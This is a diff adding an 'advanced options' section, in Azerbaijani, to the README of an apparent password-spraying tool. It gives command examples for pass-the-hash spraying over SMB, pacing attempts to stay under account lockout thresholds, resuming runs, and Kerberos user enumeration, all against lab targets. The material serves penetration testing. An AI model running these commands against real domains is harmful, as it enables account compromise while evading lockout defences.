@@ -97,6 +97,37 @@ python3 sprayhawk.py --bf --smb -d corp.local -MU users.txt -P passwords.txt --d
 
 Password spraying, **çoxlu istifadəçi + az sayda parol** məntiqi ilə işləyir — hər hesab üçün cəmi 1-2 cəhd edilir, bu da lockout riskini minimuma endirir. Brute-force isə tək bir hesaba qarşı çoxlu parol sınayır, adətən sürətlə kilidlənməyə səbəb olur.
 
+## 🆕 Qabaqcıl seçimlər
+
+**Pass-the-Hash** — parol əvəzinə NTLM hash ilə spray (SMB, `--ps`):
+
+```bash
+sprayhawk --ps -d LAB.LOCAL --dc 10.10.10.10 -U users.txt \
+    -H 31d6cfe0d16ae931b73c59d7e0c089c0 --smb
+```
+
+**Lockout-aware auto-pace** — SprayHawk domenin lockout siyasətinə əsasən raundlar
+arasındakı təhlükəsiz gözləməni özü hesablayır, beləcə cəhdlər hədni keçmir:
+
+```bash
+sprayhawk --ps ... -U users.txt -P passes.txt --smb \
+    --auto-pace --lockout-threshold 5 --observation-window 30
+```
+
+**Resume / state faylı** — uzun spray yarıda kəsilsə, gedişatı saxlayıb artıq
+yoxlanmış cütləri ötürür:
+
+```bash
+sprayhawk --ps ... --state run1.json      # eyni əmri yenidən işlət, davam edir
+```
+
+**Kerberos istifadəçi enumerasiyası** — parolsuz və lockout riski olmadan keçərli
+adları tap (AS-REP roastable hesabları da işarələyir):
+
+```bash
+sprayhawk --user-enum -d LAB.LOCAL --dc 10.10.10.10 -U users.txt
+```
+
 ## 📄 Lisenziya
 
 MIT License
